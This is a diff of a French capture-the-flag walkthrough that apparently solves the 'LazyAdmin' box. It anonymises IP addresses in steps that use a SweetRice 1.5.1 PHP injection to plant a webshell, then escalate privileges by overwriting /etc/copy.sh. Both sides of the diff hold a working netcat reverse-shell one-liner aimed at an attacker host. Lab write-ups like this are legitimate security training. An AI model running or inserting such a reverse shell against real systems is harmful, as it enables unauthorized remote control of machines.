@@ -113,7 +113,7 @@ SweetRice 1.5.1 permet d'injecter du contenu PHP arbitraire via **Ads → Add**.
 Le webshell est ensuite accessible à :
 
 ```
-http://10.128.154.177/content/inc/ads/shell.php
+http://IP_cible/content/inc/ads/shell.php
 ```
 
 ### 4. Réception du reverse shell
@@ -190,7 +190,7 @@ On remplace le contenu de `/etc/copy.sh` par un reverse shell :
 ```bash
 cat > /etc/copy.sh << EOF
 #!/bin/bash
-rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 192.168.132.52 5555 >/tmp/f
+rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc <IP_attaquant> 5555 >/tmp/f
 EOF
 chmod +x /etc/copy.sh
 ```
